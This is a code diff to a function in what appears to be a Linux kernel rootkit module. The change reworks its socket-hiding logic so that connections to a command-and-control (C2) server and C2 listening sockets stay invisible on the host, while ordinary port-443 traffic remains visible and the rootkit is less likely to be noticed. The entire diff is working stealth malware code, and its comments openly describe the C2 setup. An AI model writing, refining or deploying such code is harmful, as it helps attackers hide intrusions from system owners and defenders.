@@ -57,19 +57,43 @@ static notrace bool should_hide_sock(struct sock *sk)
     sport = ntohs(inet->inet_sport);
     dport = ntohs(inet->inet_dport);
     
-    if (is_hidden_port(sport) || is_hidden_port(dport))
-        return true;
-    
+    /* v8.5: port-only match hid EVERY 443 socket on the host — mass-hiding
+     * inconsistent with bpf_hook's should_hide_socket_port (which requires
+     * port AND (C2-IP or ANY-addr)). Align the two layers: a socket is
+     * hidden only if the port matches AND the peer is the C2 (or an
+     * unbound listener on the hidden port). */
+    if (is_hidden_port(sport) || is_hidden_port(dport)) {
+        bool peer_is_c2 = false, peer_is_any = false;
+        if (sk->sk_family == AF_INET) {
+            peer_is_c2 = is_hidden_ipv4(inet->inet_saddr) ||
+                         is_hidden_ipv4(inet->inet_daddr);
+            /* ANY-addr only hides a LISTENING socket on the hidden port
+             * (our C2 listener topology). Established third-party 443
+             * flows must stay visible. */
+            peer_is_any = (sk->sk_state == TCP_LISTEN) &&
+                          (inet->inet_saddr == htonl(INADDR_ANY) ||
+                           inet->inet_daddr == htonl(INADDR_ANY));
+        } else if (sk->sk_family == AF_INET6) {
+            peer_is_c2 = is_hidden_ipv6(&sk->sk_v6_rcv_saddr) ||
+                         is_hidden_ipv6(&sk->sk_v6_daddr);
+            peer_is_any = (sk->sk_state == TCP_LISTEN) &&
+                          (ipv6_addr_any(&sk->sk_v6_rcv_saddr) ||
+                           ipv6_addr_any(&sk->sk_v6_daddr));
+        }
+        if (peer_is_c2 || peer_is_any)
+            return true;
+    }
+
     if (sk->sk_family == AF_INET) {
         if (is_hidden_ipv4(inet->inet_saddr) || is_hidden_ipv4(inet->inet_daddr))
             return true;
     }
-    
+
     if (sk->sk_family == AF_INET6) {
         if (is_hidden_ipv6(&sk->sk_v6_rcv_saddr) || is_hidden_ipv6(&sk->sk_v6_daddr))
             return true;
     }
-    
+
     return false;
 }
 
